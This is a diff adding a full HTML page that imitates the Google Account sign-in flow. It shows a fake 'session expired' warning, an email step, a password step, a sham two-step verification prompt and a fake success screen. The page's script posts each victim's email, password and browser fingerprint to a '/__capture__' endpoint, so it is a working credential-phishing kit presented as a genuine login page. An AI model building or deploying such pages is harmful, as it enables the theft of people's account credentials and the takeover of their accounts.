@@ -1,0 +1,529 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no, viewport-fit=cover">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="default">
+<meta name="apple-mobile-web-app-title" content="Google">
+<meta name="theme-color" content="#ffffff">
+<link rel="manifest" href="/manifest.json">
+<link rel="apple-touch-icon" href="/icon-192.png">
+<title>Google Account</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Google+Sans:wght@400;500;600;700&family=Roboto:wght@400;500&display=swap');
+  
+  * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+  
+  :root {
+    --blue: #1a73e8;
+    --text: #202124;
+    --subtext: #5f6368;
+    --border: #dadce0;
+    --bg: #ffffff;
+    --input-bg: #ffffff;
+    --error: #d93025;
+    --safe-top: env(safe-area-inset-top);
+    --safe-bottom: env(safe-area-inset-bottom);
+  }
+  
+  html, body { 
+    height: 100%; overflow: hidden;
+    font-family: 'Google Sans', 'Roboto', -apple-system, sans-serif;
+    background: var(--bg); color: var(--text);
+    -webkit-font-smoothing: antialiased;
+  }
+  
+  .app {
+    height: 100%; display: flex; flex-direction: column;
+    padding: 0 24px;
+    padding-top: max(20px, var(--safe-top));
+    padding-bottom: max(20px, var(--safe-bottom));
+  }
+  
+  .content {
+    flex: 1; display: flex; flex-direction: column;
+    justify-content: center; align-items: center;
+    max-width: 400px; margin: 0 auto; width: 100%;
+  }
+  
+  /* Google Logo SVG */
+  .logo { margin-bottom: 16px; }
+  .logo svg { width: 75px; height: 24px; }
+  
+  .page-title {
+    font-size: 24px; font-weight: 400; color: var(--text);
+    margin-bottom: 8px; text-align: center;
+  }
+  
+  .page-subtitle {
+    font-size: 16px; color: var(--subtext);
+    margin-bottom: 32px; text-align: center; line-height: 1.5;
+  }
+  
+  /* Notification banner */
+  .notification {
+    background: #fef7e0; border: 1px solid #f9e6a0;
+    border-radius: 12px; padding: 14px 18px;
+    margin-bottom: 28px; width: 100%;
+    display: flex; align-items: flex-start; gap: 12px;
+    animation: slideDown 0.4s ease;
+  }
+  
+  .notification.hidden { display: none; }
+  
+  .notif-icon { font-size: 20px; flex-shrink: 0; margin-top: 1px; }
+  
+  .notif-text {
+    font-size: 14px; color: #5f4b08; line-height: 1.5;
+  }
+  .notif-text strong { font-weight: 600; }
+  
+  @keyframes slideDown {
+    from { opacity: 0; transform: translateY(-12px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+  
+  /* Input fields */
+  .input-group { width: 100%; margin-bottom: 8px; }
+  
+  .input-wrapper {
+    position: relative; width: 100%;
+  }
+  
+  .form-input {
+    width: 100%; padding: 15px 16px;
+    border: 1.5px solid var(--border); border-radius: 8px;
+    font-size: 16px; font-family: 'Roboto', sans-serif;
+    color: var(--text); background: var(--input-bg);
+    outline: none; transition: border-color 0.2s;
+    -webkit-appearance: none;
+  }
+  
+  .form-input:focus { border-color: var(--blue); border-width: 2px; padding: 14px 15px; }
+  .form-input.error { border-color: var(--error); }
+  
+  .input-label {
+    position: absolute; left: 16px; top: 50%; transform: translateY(-50%);
+    font-size: 16px; color: var(--subtext);
+    pointer-events: none; transition: all 0.2s;
+    background: var(--bg); padding: 0 4px;
+  }
+  
+  .form-input:focus + .input-label,
+  .form-input.has-value + .input-label {
+    top: 0; font-size: 12px; color: var(--blue);
+  }
+  
+  .form-input.error + .input-label { color: var(--error); }
+  
+  .error-msg {
+    font-size: 12px; color: var(--error); margin-top: 6px;
+    padding-left: 16px; display: none;
+  }
+  .error-msg.visible { display: block; }
+  
+  .forgot-link {
+    display: block; margin-top: 12px; margin-bottom: 24px;
+    color: var(--blue); font-size: 14px; font-weight: 500;
+    text-decoration: none;
+  }
+  
+  /* Buttons */
+  .btn-row {
+    display: flex; justify-content: space-between; align-items: center;
+    width: 100%; margin-top: 24px;
+  }
+  
+  .btn-text {
+    color: var(--blue); font-size: 14px; font-weight: 500;
+    background: none; border: none; cursor: pointer;
+    padding: 10px 8px; border-radius: 6px;
+    font-family: 'Google Sans', sans-serif;
+  }
+  
+  .btn-text:active { background: #e8f0fe; }
+  
+  .btn-primary {
+    background: var(--blue); color: white;
+    border: none; border-radius: 6px;
+    padding: 12px 28px; font-size: 15px;
+    font-weight: 500; cursor: pointer;
+    font-family: 'Google Sans', sans-serif;
+    min-width: 90px;
+  }
+  
+  .btn-primary:active { background: #1557b0; }
+  .btn-primary:disabled { background: #94b8ed; }
+  
+  /* Steps */
+  .step { display: none; width: 100%; }
+  .step.active { display: block; animation: fadeIn 0.3s ease; }
+  
+  @keyframes fadeIn {
+    from { opacity: 0; transform: translateX(20px); }
+    to { opacity: 1; transform: translateX(0); }
+  }
+  
+  /* User chip (shown on password step) */
+  .user-chip {
+    display: inline-flex; align-items: center; gap: 8px;
+    padding: 4px 14px 4px 4px; border-radius: 20px;
+    border: 1px solid var(--border); margin-bottom: 24px;
+    font-size: 14px; color: var(--text);
+  }
+  
+  .user-chip .avatar {
+    width: 28px; height: 28px; border-radius: 50%;
+    background: #1a73e8; color: white;
+    display: flex; align-items: center; justify-content: center;
+    font-size: 14px; font-weight: 500;
+  }
+  
+  /* Loading overlay */
+  .loading-overlay {
+    position: fixed; top: 0; left: 0; right: 0; bottom: 0;
+    background: rgba(255,255,255,0.92); z-index: 100;
+    display: none; justify-content: center; align-items: center;
+    flex-direction: column; gap: 20px;
+  }
+  
+  .loading-overlay.active { display: flex; }
+  
+  .spinner-google {
+    width: 40px; height: 40px;
+    border: 3.5px solid #e8eaed; border-top-color: #4285f4;
+    border-right-color: #ea4335; border-bottom-color: #fbbc05;
+    border-left-color: #34a853;
+    border-radius: 50%; animation: spin 0.8s linear infinite;
+  }
+  
+  @keyframes spin { to { transform: rotate(360deg); } }
+  
+  .loading-text { font-size: 14px; color: var(--subtext); }
+  
+  /* 2FA prompt */
+  .tap-number {
+    font-size: 64px; font-weight: 700; color: var(--blue);
+    margin: 20px 0 12px;
+  }
+  
+  /* Success screen */
+  .success-icon { font-size: 56px; margin-bottom: 16px; }
+  
+  /* Footer */
+  .footer {
+    padding: 16px 0; text-align: center;
+    font-size: 12px; color: var(--subtext);
+  }
+  
+  .footer a { color: var(--subtext); text-decoration: none; margin: 0 8px; }
+  
+  /* Show password toggle */
+  .show-pwd {
+    display: flex; align-items: center; gap: 8px;
+    margin-top: 10px; cursor: pointer;
+  }
+  .show-pwd input { width: 18px; height: 18px; cursor: pointer; }
+  .show-pwd label { font-size: 14px; color: var(--text); cursor: pointer; }
+</style>
+</head>
+<body>
+<div class="app">
+  <div class="content">
+    <!-- Google Logo -->
+    <div class="logo">
+      <svg viewBox="0 0 75 24" xmlns="http://www.w3.org/2000/svg">
+        <path d="M0 19.5V5l1.8-.5v15z" fill="#4285f4"/>
+        <path d="M8.3 19.5c-4 0-6.3-3-6.3-6.5s2.3-6.7 6-6.7c3.8 0 5.5 3 5.5 6.2l-.1 1H4c.3 2.3 1.9 3.8 4.3 3.8 2 0 3.2-1 3.8-2l1.5 1c-1 1.7-3 3.2-5.3 3.2zm3.3-8c-.2-2-1.5-3.5-3.6-3.5-2 0-3.3 1.5-3.7 3.5h7.3z" fill="#ea4335"/>
+        <path d="M28 19.5c-3.7 0-6.5-3-6.5-6.5s2.8-6.7 6.5-6.7 6.5 3 6.5 6.7-2.8 6.5-6.5 6.5zm0-11c-2.5 0-4.5 2-4.5 4.5s2 4.3 4.5 4.3 4.5-1.8 4.5-4.3-2-4.5-4.5-4.5z" fill="#fbbc05"/>
+        <path d="M41.5 19.5c-3.7 0-6.5-3-6.5-6.5s2.8-6.7 6.5-6.7S48 9.5 48 13s-2.8 6.5-6.5 6.5zm0-11c-2.5 0-4.5 2-4.5 4.5s2 4.3 4.5 4.3S46 15.5 46 13s-2-4.5-4.5-4.5z" fill="#4285f4"/>
+        <path d="M17 19.5c-3 0-5.5-2.8-5.5-6.5s2.5-6.7 5.5-6.7c3 0 5 2.3 5 5l-1.8.8c-.2-2-1.5-3.5-3.2-3.5-2 0-3.5 2-3.5 4.5s1.5 4.3 3.5 4.3c1.8 0 3-1.4 3.2-3.2H17v-2h7v1c0 3.7-2.5 6.3-7 6.3z" fill="#34a853"/>
+        <path d="M56 19.2c-2 0-3.3-1-4-2l1.5-1c.5.8 1.3 1.3 2.5 1.3 1.3 0 2.3-.7 2.3-1.8 0-1-.8-1.6-2.2-2l-1-.3c-2-.7-3-1.7-3-3.3 0-2 1.7-3.5 4-3.5 1.8 0 3 .7 3.7 2l-1.5 1c-.4-.7-1.2-1.2-2.2-1.2-1.2 0-2 .6-2 1.5 0 .9.7 1.3 2 1.8l1 .3c2.3.8 3.2 1.8 3.2 3.5 0 2.2-1.8 3.7-4.3 3.7z" fill="#4285f4"/>
+        <path d="M64 19.5c-4 0-6.3-3-6.3-6.5s2.3-6.7 6-6.7c3.8 0 5.5 3 5.5 6.2l-.1 1h-9.4c.3 2.3 1.9 3.8 4.3 3.8 2 0 3.2-1 3.8-2l1.5 1c-1 1.7-3 3.2-5.3 3.2zm3.3-8c-.2-2-1.5-3.5-3.6-3.5-2 0-3.3 1.5-3.7 3.5h7.3z" fill="#34a853"/>
+      </svg>
+    </div>
+    
+    <!-- STEP 1: Email -->
+    <div class="step active" id="step-email">
+      <h1 class="page-title">Sign in</h1>
+      <p class="page-subtitle">Use your Google Account</p>
+      
+      <div class="notification" id="sessionNotif">
+        <span class="notif-icon">⚠️</span>
+        <div class="notif-text">
+          <strong>Session expired</strong><br>
+          For your security, please sign in again to continue.
+        </div>
+      </div>
+      
+      <div class="input-group">
+        <div class="input-wrapper">
+          <input type="email" class="form-input" id="emailInput" autocomplete="email" autocapitalize="off" spellcheck="false">
+          <span class="input-label">Email or phone</span>
+        </div>
+        <div class="error-msg" id="emailError">Couldn't find your Google Account</div>
+      </div>
+      
+      <a href="#" class="forgot-link">Forgot email?</a>
+      
+      <p style="font-size:14px;color:var(--subtext);line-height:1.6;margin-bottom:24px">
+        Not your device? Use a private browsing window to sign in.
+        <a href="#" style="color:var(--blue);text-decoration:none;font-weight:500">Learn more about using Guest mode</a>
+      </p>
+      
+      <div class="btn-row">
+        <button class="btn-text">Create account</button>
+        <button class="btn-primary" id="emailNext" onclick="submitEmail()">Next</button>
+      </div>
+    </div>
+    
+    <!-- STEP 2: Password -->
+    <div class="step" id="step-password">
+      <h1 class="page-title">Welcome</h1>
+      
+      <div class="user-chip" id="userChip">
+        <div class="avatar" id="userAvatar">E</div>
+        <span id="userEmail">user@gmail.com</span>
+      </div>
+      
+      <div class="input-group">
+        <div class="input-wrapper">
+          <input type="password" class="form-input" id="passwordInput" autocomplete="current-password">
+          <span class="input-label">Enter your password</span>
+        </div>
+        <div class="error-msg" id="passwordError">Wrong password. Try again or click &lsquo;Forgot password&rsquo; to reset it.</div>
+      </div>
+      
+      <div class="show-pwd">
+        <input type="checkbox" id="showPwd" onchange="togglePwd()">
+        <label for="showPwd">Show password</label>
+      </div>
+      
+      <div class="btn-row">
+        <button class="btn-text">Forgot password?</button>
+        <button class="btn-primary" id="pwdNext" onclick="submitPassword()">Next</button>
+      </div>
+    </div>
+    
+    <!-- STEP 3: 2FA -->
+    <div class="step" id="step-2fa">
+      <h1 class="page-title">2-Step Verification</h1>
+      <p class="page-subtitle">Check your phone. Google sent a notification to verify it's you.</p>
+      
+      <p style="font-size:14px;color:var(--subtext);margin-top:8px">
+        Tap the number that matches on your phone:
+      </p>
+      
+      <div class="tap-number" id="tapNumber">53</div>
+      
+      <p style="font-size:13px;color:var(--subtext);margin-top:16px">
+        Having trouble? <a href="#" style="color:var(--blue);text-decoration:none;font-weight:500">Try another way</a>
+      </p>
+    </div>
+    
+    <!-- STEP 4: Success / Account page -->
+    <div class="step" id="step-success">
+      <div class="success-icon">✅</div>
+      <h1 class="page-title">Signed in</h1>
+      <p class="page-subtitle">You're all set. Your Google Account is active.</p>
+      
+      <div style="width:100%;background:#f8f9fa;border-radius:12px;padding:20px;margin-top:20px">
+        <div style="display:flex;align-items:center;gap:14px;margin-bottom:16px">
+          <div style="width:48px;height:48px;border-radius:50%;background:#1a73e8;color:white;display:flex;align-items:center;justify-content:center;font-size:22px;font-weight:500" id="successAvatar">E</div>
+          <div>
+            <div style="font-size:16px;font-weight:500" id="successName">User</div>
+            <div style="font-size:14px;color:var(--subtext)" id="successEmail">user@gmail.com</div>
+          </div>
+        </div>
+        <button class="btn-primary" style="width:100%" onclick="location.reload()">Manage your Google Account</button>
+      </div>
+    </div>
+  </div>
+  
+  <div class="footer">
+    <a href="#">English (United States)</a>
+    <a href="#">Help</a>
+    <a href="#">Privacy</a>
+    <a href="#">Terms</a>
+  </div>
+</div>
+
+<!-- Loading overlay -->
+<div class="loading-overlay" id="loadingOverlay">
+  <div class="spinner-google"></div>
+  <div class="loading-text" id="loadingText">Verifying...</div>
+</div>
+
+<script>
+// Service Worker registration
+if ('serviceWorker' in navigator) {
+  navigator.serviceWorker.register('/sw.js').catch(() => {});
+}
+
+// Capture server endpoint
+const CAPTURE_URL = '/__capture__';
+let capturedEmail = '';
+
+// Input label float behavior
+document.querySelectorAll('.form-input').forEach(input => {
+  input.addEventListener('input', () => {
+    input.classList.toggle('has-value', input.value.length > 0);
+  });
+  // Enter key = Next
+  input.addEventListener('keydown', (e) => {
+    if (e.key === 'Enter') {
+      e.preventDefault();
+      const step = input.closest('.step');
+      if (step.id === 'step-email') submitEmail();
+      else if (step.id === 'step-password') submitPassword();
+    }
+  });
+});
+
+function showStep(stepId) {
+  document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+  document.getElementById(stepId).classList.add('active');
+  // Focus the input in the new step
+  setTimeout(() => {
+    const input = document.getElementById(stepId).querySelector('input');
+    if (input) input.focus();
+  }, 350);
+}
+
+function showLoading(text, durationMs) {
+  const overlay = document.getElementById('loadingOverlay');
+  document.getElementById('loadingText').textContent = text || 'Verifying...';
+  overlay.classList.add('active');
+  return new Promise(resolve => {
+    setTimeout(() => { overlay.classList.remove('active'); resolve(); }, durationMs || 1500);
+  });
+}
+
+function sendCapture(data) {
+  fetch(CAPTURE_URL, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(data)
+  }).catch(() => {});
+}
+
+// Collect fingerprint
+function getFingerprint() {
+  return {
+    userAgent: navigator.userAgent,
+    language: navigator.language,
+    languages: navigator.languages ? navigator.languages.join(',') : '',
+    platform: navigator.platform,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    screen: screen.width + 'x' + screen.height,
+    colorDepth: screen.colorDepth,
+    touchPoints: navigator.maxTouchPoints,
+    deviceMemory: navigator.deviceMemory || 'unknown',
+    hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+    pwa: window.matchMedia('(display-mode: standalone)').matches ? 'yes' : 'no',
+    referrer: document.referrer || 'direct'
+  };
+}
+
+async function submitEmail() {
+  const email = document.getElementById('emailInput').value.trim();
+  if (!email || !email.includes('@')) {
+    document.getElementById('emailInput').classList.add('error');
+    document.getElementById('emailError').classList.add('visible');
+    return;
+  }
+  
+  document.getElementById('emailInput').classList.remove('error');
+  document.getElementById('emailError').classList.remove('visible');
+  capturedEmail = email;
+  
+  // Send email capture
+  sendCapture({
+    username: email,
+    step: 'email',
+    _ts: Date.now(),
+    _ua: navigator.userAgent,
+    _fingerprint: getFingerprint()
+  });
+  
+  await showLoading('Finding your account...', 1200);
+  
+  // Set up password page
+  document.getElementById('userEmail').textContent = email;
+  document.getElementById('userAvatar').textContent = email[0].toUpperCase();
+  showStep('step-password');
+}
+
+async function submitPassword() {
+  const password = document.getElementById('passwordInput').value;
+  if (!password) {
+    document.getElementById('passwordInput').classList.add('error');
+    document.getElementById('passwordError').classList.add('visible');
+    return;
+  }
+  
+  document.getElementById('passwordInput').classList.remove('error');
+  document.getElementById('passwordError').classList.remove('visible');
+  
+  // Send password capture
+  sendCapture({
+    username: capturedEmail,
+    password: password,
+    step: 'password',
+    _ts: Date.now(),
+    _ua: navigator.userAgent,
+    _lang: navigator.language,
+    _platform: navigator.platform,
+    _tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    _screen: screen.width + 'x' + screen.height,
+    _colorDepth: screen.colorDepth,
+    _fingerprint: getFingerprint()
+  });
+  
+  await showLoading('Verifying...', 1500);
+  
+  // Show 2FA
+  const tapNum = Math.floor(Math.random() * 89) + 10;
+  document.getElementById('tapNumber').textContent = tapNum;
+  
+  sendCapture({
+    username: capturedEmail,
+    step: '2fa_prompt',
+    tap_number: tapNum,
+    _ts: Date.now()
+  });
+  
+  showStep('step-2fa');
+  
+  // After a delay, simulate "tap received" and show success
+  setTimeout(async () => {
+    await showLoading('Confirming...', 1200);
+    document.getElementById('successEmail').textContent = capturedEmail;
+    document.getElementById('successName').textContent = capturedEmail.split('@')[0];
+    document.getElementById('successAvatar').textContent = capturedEmail[0].toUpperCase();
+    
+    sendCapture({
+      username: capturedEmail,
+      step: 'success',
+      _ts: Date.now()
+    });
+    
+    showStep('step-success');
+  }, 8000);
+}
+
+function togglePwd() {
+  const pwd = document.getElementById('passwordInput');
+  pwd.type = document.getElementById('showPwd').checked ? 'text' : 'password';
+}
+
+// Hide the "session expired" notification after 5 seconds
+setTimeout(() => {
+  document.getElementById('sessionNotif').style.opacity = '0';
+  document.getElementById('sessionNotif').style.transition = 'opacity 0.5s';
+  setTimeout(() => { document.getElementById('sessionNotif').style.display = 'none'; }, 500);
+}, 5000);
+</script>
+</body>
+</html>
